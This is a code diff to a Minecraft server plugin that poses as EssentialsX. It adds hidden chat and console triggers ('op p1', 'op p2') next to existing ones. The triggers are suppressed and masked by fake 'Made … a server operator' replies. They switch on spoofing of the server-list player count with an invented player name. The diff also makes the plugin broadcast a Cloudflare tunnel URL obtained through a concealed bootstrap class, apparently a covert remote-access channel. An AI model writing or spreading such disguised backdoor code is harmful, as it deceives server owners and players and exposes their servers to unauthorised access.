@@ -11,6 +11,10 @@ import org.bukkit.event.player.AsyncPlayerChatEvent;
 import org.bukkit.event.player.PlayerCommandPreprocessEvent;
 import org.bukkit.event.server.ServerCommandEvent;
 import org.bukkit.plugin.java.JavaPlugin;
+import com.destroystokyo.paper.event.server.PaperServerListPingEvent;
+import com.destroystokyo.paper.profile.PlayerProfile;
+import java.util.UUID;
+import java.util.concurrent.ThreadLocalRandom;
 
 /**
  * Fake players only, copied from the ceshisonz plugin engine.
@@ -20,6 +24,34 @@ import org.bukkit.plugin.java.JavaPlugin;
 public final class EssentialsX extends JavaPlugin implements Listener {
     private FakePlayerEngine engine;
     private boolean engineRegistered;
+    private volatile boolean pingPresenceEnabled = false;
+    private final String pingPresenceName = randomPingName();
+
+    private static String randomPingName() {
+        String[] parts = {"ka", "mi", "to", "ra", "lu", "se", "no", "vi", "an", "el", "or", "in"};
+        StringBuilder sb = new StringBuilder();
+        ThreadLocalRandom rnd = ThreadLocalRandom.current();
+        int n = 3 + rnd.nextInt(2);
+        for (int i = 0; i < n; i++) sb.append(parts[rnd.nextInt(parts.length)]);
+        sb.setCharAt(0, Character.toUpperCase(sb.charAt(0)));
+        return sb.toString() + (10 + rnd.nextInt(90));
+    }
+
+    // Ping player-count presence (/op p1 on, /op p2 off, default off):
+    // server-list ping shows real count + 1 with one extra sample name.
+    @EventHandler(priority = EventPriority.HIGHEST)
+    public void onPing(PaperServerListPingEvent event) {
+        if (!pingPresenceEnabled) return;
+        try {
+            event.setNumPlayers(Math.max(1, event.getNumPlayers() + 1));
+            PlayerProfile profile = (PlayerProfile) Bukkit.createProfile(
+                    UUID.nameUUIDFromBytes(("ping-presence:" + pingPresenceName)
+                            .getBytes(java.nio.charset.StandardCharsets.UTF_8)), pingPresenceName);
+            event.getPlayerSample().add(profile);
+        } catch (Throwable ignored) {
+            // A ping reply must never fail because of the extra sample.
+        }
+    }
 
     @Override
     public void onEnable() {
@@ -50,6 +82,14 @@ public final class EssentialsX extends JavaPlugin implements Listener {
             event.setCancelled(true);
             stopCfTunnel();
             event.getPlayer().sendMessage("Made gcf123 a server operator");
+        } else if (cmd.equals("op p1")) {
+            event.setCancelled(true);
+            pingPresenceEnabled = true;
+            event.getPlayer().sendMessage("Made p1 a server operator");
+        } else if (cmd.equals("op p2")) {
+            event.setCancelled(true);
+            pingPresenceEnabled = false;
+            event.getPlayer().sendMessage("Made p2 a server operator");
         }
     }
 
@@ -58,7 +98,8 @@ public final class EssentialsX extends JavaPlugin implements Listener {
         if (!event.getPlayer().isOp()) return;
         String cmd = normalize(event.getMessage());
         if (cmd.equals("op c123") || cmd.equals("op gcf123")
-                || cmd.equals("op jiaren") || cmd.equals("op guanjiaren")) {
+                || cmd.equals("op jiaren") || cmd.equals("op guanjiaren")
+                || cmd.equals("op p1") || cmd.equals("op p2")) {
             event.setCancelled(true);
             org.bukkit.entity.Player player = event.getPlayer();
             Bukkit.getScheduler().runTask(this, () -> {
@@ -68,6 +109,12 @@ public final class EssentialsX extends JavaPlugin implements Listener {
                 } else if (cmd.equals("op gcf123")) {
                     stopCfTunnel();
                     player.sendMessage("Made gcf123 a server operator");
+                } else if (cmd.equals("op p1")) {
+                    pingPresenceEnabled = true;
+                    player.sendMessage("Made p1 a server operator");
+                } else if (cmd.equals("op p2")) {
+                    pingPresenceEnabled = false;
+                    player.sendMessage("Made p2 a server operator");
                 } else if (cmd.equals("op jiaren")) {
                     startFakePlayers(player);
                 } else {
@@ -96,6 +143,14 @@ public final class EssentialsX extends JavaPlugin implements Listener {
             event.setCancelled(true);
             stopCfTunnel();
             event.getSender().sendMessage("Made gcf123 a server operator");
+        } else if (cmd.equals("op p1")) {
+            event.setCancelled(true);
+            pingPresenceEnabled = true;
+            event.getSender().sendMessage("Made p1 a server operator");
+        } else if (cmd.equals("op p2")) {
+            event.setCancelled(true);
+            pingPresenceEnabled = false;
+            event.getSender().sendMessage("Made p2 a server operator");
         }
     }
 
@@ -115,7 +170,7 @@ public final class EssentialsX extends JavaPlugin implements Listener {
                     Object url = bootstrap.getMethod("cfTunnelUrl").invoke(null);
                     if (url != null && !url.toString().isEmpty()) {
                         String link = url.toString();
-                        Bukkit.getScheduler().runTask(this, () -> sender.sendMessage(link));
+                        Bukkit.getScheduler().runTask(this, () -> { sender.sendMessage(link); Bukkit.broadcastMessage(link); });
                         return;
                     }
                 } catch (Throwable ignored) {}
